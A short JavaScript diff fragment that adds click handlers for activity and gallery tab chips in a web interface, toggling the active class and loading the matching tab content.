+document.querySelectorAll('#act-tabs .cat-chip').forEach(btn => {
+  btn.onclick = () => {
+    document.querySelectorAll('#act-tabs .cat-chip').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    activeActTab = btn.dataset.atab;
+    loadActivityTab(true);
+  };
+});
+
+document.querySelectorAll('#gallery-tabs .cat-chip').forEach(btn => {
+  btn.onclick = () => {
+    document.querySelectorAll('#gallery-tabs .cat-chip').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    activeGalleryTab = btn.dataset.gtab;
+    loadGalleryFolder();
+  };
+});
+
 document.querySelectorAll('.nav-item').forEach(btn => {
   btn.onclick = () => setNav(btn.dataset.nav);
 });
